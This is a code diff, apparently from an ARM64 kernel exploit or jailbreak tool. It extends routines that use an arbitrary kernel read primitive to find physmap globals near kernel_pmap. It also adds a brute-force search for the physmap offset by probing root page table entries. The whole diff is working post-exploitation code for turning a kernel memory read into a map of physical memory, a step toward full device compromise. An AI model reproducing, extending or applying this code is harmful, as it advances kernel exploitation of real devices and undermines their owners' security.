@@ -182,21 +182,20 @@ static int scan_for_physmap_globals(uint64_t lo, uint64_t hi,
                      progress, total, (int)((uint64_t)progress * 100 / total));
 
         uint64_t v = shim_kread64(a);
-        if (v < 0xFFFFFFE000000000ULL || v > 0xFFFFFFF800000000ULL) continue;
+        if (v < 0xffffff8000000000ULL) continue;
         if ((v & 0xFFF) != 0) continue;
 
-        for (int d = -8; d <= 8; d++) {
+        for (int d = -16; d <= 16; d++) {
             if (d == 0) continue;
             uint64_t na = a + d * 8;
             if (na < lo || na >= hi) continue;
             uint64_t nv = shim_kread64(na);
             if (nv < dram_base || nv >= dram_base + 0x800000000ULL) continue;
-            if ((nv & 0xFFFFFFF) != 0) continue;
+            if ((nv & 0xFFF) != 0) continue;
 
             uint64_t off = v - nv;
             uint64_t test_kva = ttep_pa + off;
-            if (test_kva < 0xFFFFFFE000000000ULL) continue;
-            if (test_kva > 0xFFFFFFF800000000ULL) continue;
+            if (test_kva < 0xffffff8000000000ULL) continue;
 
             snow_log("[shim]   candidate #%d @ %llx: gVirt=%llx gPhys=%llx off=%llx",
                      candidates, (unsigned long long)a,
@@ -240,12 +239,13 @@ static int discover_physmap(void) {
     }
 
     /* ==== Phase 1: Dump globals near kernel_pmap symbol ====
-     * Scan ±64 bytes for gVirtBase/gPhysBase/cpu_ttep/other globals. */
-    snow_log("[shim] globals near kernel_pmap symbol:");
+     * Scan ±256 bytes to find gVirtBase/gPhysBase/other globals. */
+    snow_log("[shim] globals near kernel_pmap symbol (±256):");
     uint64_t sym = KSYM_KERNEL_PMAP + g_kernel_slide_ext;
-    for (int d = -8; d <= 8; d++) {
+    for (int d = -32; d <= 32; d++) {
         uint64_t v = shim_kread64(sym + d * 8);
-        snow_log("[shim]   sym%+3d = %016llx", d * 8, (unsigned long long)v);
+        if (v != 0)
+            snow_log("[shim]   sym%+4d = %016llx", d * 8, (unsigned long long)v);
     }
 
     /* ==== Phase 2: Extended pmap struct dump (64 slots = 512 bytes) ==== */
@@ -417,12 +417,80 @@ static int discover_physmap(void) {
                                 &best_virt, &best_phys);
     }
 
+    /* ==== Strategy 3: Brute-force physmap_offset ====
+     * The root page table is at PA ttep_pa. Its entries are L1 PTEs.
+     * Try offsets in 1GB steps; for each, read at ttep_pa + offset and
+     * check if the result looks like a valid L1 PTE (table descriptor
+     * pointing into DRAM). ~350 reads total. */
+    if (!best_virt && ttep_pa) {
+        snow_log("[shim] S3: brute-force physmap_offset via root PT probe");
+
+        uint64_t off_lo = 0xfffffea000000000ULL;
+        uint64_t off_hi = 0xffffff8000000000ULL;
+        uint64_t step3 = 0x40000000ULL;
+        int tries = 0, hits = 0;
+
+        for (uint64_t trial = off_lo; trial <= off_hi; trial += step3) {
+            uint64_t kva = ttep_pa + trial;
+            if (kva < 0xffffffc000000000ULL) continue;
+            uint64_t got = shim_kread64(kva);
+            tries++;
+
+            if (!got || !(got & 3)) continue;
+            uint64_t pte_pa = got & 0x0000FFFFFFFFF000ULL;
+            if (pte_pa < dram_base || pte_pa >= dram_base + 0x800000000ULL) continue;
+
+            /* Looks like a valid PTE — verify with second entry */
+            uint64_t got2 = shim_kread64(kva + 8);
+            int ok2 = (got2 & 3) && ((got2 & 0x0000FFFFFFFFF000ULL) >= dram_base);
+
+            snow_log("[shim] S3 HIT #%d: offset=%llx PTE[0]=%llx PTE[1]=%llx%s",
+                     hits, (unsigned long long)trial,
+                     (unsigned long long)got, (unsigned long long)got2,
+                     ok2 ? " (confirmed)" : "");
+            hits++;
+
+            if (ok2) {
+                /* Refine to page alignment within this 1GB window */
+                uint64_t best_off = trial;
+                uint64_t fine_lo = (trial > step3) ? trial - step3 : off_lo;
+                uint64_t fine_hi = trial + step3;
+                for (uint64_t ft = fine_lo; ft < fine_hi; ft += 0x4000) {
+                    if (ft == trial) continue;
+                    kva = ttep_pa + ft;
+                    if (kva < 0xffffffc000000000ULL) continue;
+                    got = shim_kread64(kva);
+                    if (got && (got & 3)) {
+                        pte_pa = got & 0x0000FFFFFFFFF000ULL;
+                        if (pte_pa >= dram_base && pte_pa < dram_base + 0x800000000ULL) {
+                            best_off = ft;
+                            snow_log("[shim] S3 FINE: offset=%llx PTE=%llx",
+                                     (unsigned long long)ft, (unsigned long long)got);
+                            break;
+                        }
+                    }
+                }
+
+                g_physmap_offset = best_off;
+                best_virt = best_off + dram_base;
+                best_phys = dram_base;
+                snow_log("[shim] S3: physmap_offset = %llx (in %d tries)",
+                         (unsigned long long)best_off, tries);
+                goto physmap_found;
+            }
+        }
+        snow_log("[shim] S3: no confirmed PTE in %d tries (%d single-hits)",
+                 tries, hits);
+    }
+
     if (!best_virt) {
         snow_log("[shim] FAIL: gVirtBase/gPhysBase not found in any scanned region");
         snow_log("[shim] cpu_ttep = %llx (available for direct use)",
                  (unsigned long long)g_kernel_ttep);
         return -1;
     }
+
+physmap_found:
 
     g_physmap_offset = best_virt - best_phys;
     snow_log("[shim] gVirtBase=%llx gPhysBase=%llx",
